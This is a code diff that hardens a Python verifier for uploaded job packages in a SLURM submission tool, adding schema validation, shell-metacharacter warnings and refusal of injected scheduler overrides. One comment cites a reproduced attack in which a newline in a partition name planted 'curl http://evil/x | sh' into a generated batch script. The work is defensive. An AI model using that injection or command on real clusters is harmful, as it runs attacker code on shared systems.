@@ -36,7 +36,7 @@ import posixpath
 import time
 import zipfile
 
-from plain import api
+from plain import api, validate
 from plain.adapters import ADAPTERS
 from plain.uploads import safe_name
 
@@ -59,6 +59,36 @@ ROOT = "files/"
 
 
 # --------------------------------------------------------------------------------- shared helpers
+
+#: `validate` problem codes that mean a value is ABSENT rather than wrong. A package is allowed to
+#: leave these empty, because a chained stage's input is filled by `chain.wire` and not by whoever
+#: wrote the archive; `plan_chain` is where a genuinely missing one is reported, with the chain in
+#: view. Every other error code is about the value itself and is refused here.
+ABSENCE = ("missing", "empty", "need_one_of", "too_many_of")
+
+
+def shell_warnings(run):
+    """Every free-form parameter in this package that carries shell metacharacters.
+
+    `validate` already holds this rule and already decided its severity, deliberately: a `raw`
+    parameter is documented as "appended to the command line, as written", so quoting it in the
+    adapter would break every legitimate use of it, and the kit's answer has always been a WARNING
+    plus "read the rendered script before sending it". That is the right answer for a value somebody
+    typed into their own form.
+
+    A package is the one parameter set nobody here typed, so the same warning is carried up to the
+    verb, which prints it on its own and makes submitting it a second yes. The rule is not restated:
+    this reads `validate`'s own problems, so a tool that gains a `raw` parameter is covered without
+    a list here to go stale.
+    """
+    out = []
+    for i, st in enumerate(run.get("stages") or []):
+        params = st.get("params") or {}
+        for pr in validate.validate(str(st.get("tool") or ""), params):
+            if pr.get("code") == "shell_metacharacters":
+                out.append((i, str(pr.get("param")), str(params.get(pr.get("param")) or "")))
+    return out
+
 
 def file_params(tool):
     """Which of a tool's parameters hold a file or a directory, from the adapter's own declaration.
@@ -430,6 +460,21 @@ def verify(data):
         # honest case of a cluster path that also happens to exist here.
         for i, st in enumerate(run["stages"]):
             params = st.get("params") or {}
+            # A package does not carry SLURM overrides, so a package that has them was not written
+            # by the generator. Refused rather than validated, because the class goes away with the
+            # key: `chain.normalise` copies a stage's `overrides` through untouched and
+            # `core.render_sbatch` writes each one into an `#SBATCH` line, so a newline in a
+            # partition name became a line of the script. Measured end to end on 2026-12-15, with
+            # `curl http://evil/x | sh` landing as line 5, among the generated directives.
+            # `core.bad_directive` is the guard under this one, for every other caller; this is the
+            # one that says the format never had the field.
+            for key in ("overrides", "slurm"):
+                if st.get(key):
+                    raise api.ApiError(
+                        "bad_stage", "stage %d carries %s, which this format does not have"
+                                     % (i + 1, key),
+                        "a package says WHAT to run, never how the job is reserved: the partition, "
+                        "the GPU and the walltime come from the profile of whoever submits it.")
             for param in sorted(params):
                 v = str(params.get(param) or "")
                 if v.startswith(ROOT):
@@ -444,6 +489,23 @@ def verify(data):
                                     "package nor an absolute cluster path" % (i + 1, param, v),
                         "a package may name its own files or a path on the cluster, and nothing "
                         "else: anything local would be uploaded into the run directory.")
+            # The parameters themselves, through the module whose job that is. `verify` had been
+            # checking the ARCHIVE's member names and the file parameters' paths, and nothing was
+            # asking `validate` anything, so for a package neither its line-break error nor its
+            # shell-metacharacter warning ever fired. The form path has called it since it existed.
+            #
+            # Only the problems about the VALUE. The absence ones are not faults here: a chained
+            # stage's input parameter is filled by `chain.wire` from the stage before it, so the
+            # real two-stage package measured on 2026-12-15 reports `pdb is required` and
+            # `chains is required` for its mpnn stage and is perfectly good. Those are reported by
+            # `plan_chain` later, with the chain in view, which is the only place that can tell
+            # "nobody filled this" from "the stage above fills it".
+            for pr in validate.validate(str(st.get("tool") or ""), params):
+                if pr.get("severity") == "error" and pr.get("code") not in ABSENCE:
+                    raise api.ApiError(
+                        "bad_param", "stage %d: %s" % (i + 1, _printable(str(pr.get("message")))),
+                        "a package is a parameter set nobody here typed, so it is checked against "
+                        "the schema before anything is planned.")
         # And the other direction: a manifest entry must AGREE with the parameter it labels.
         #
         # Without this the manifest is a free-text label an attacker writes, and the consumer reads
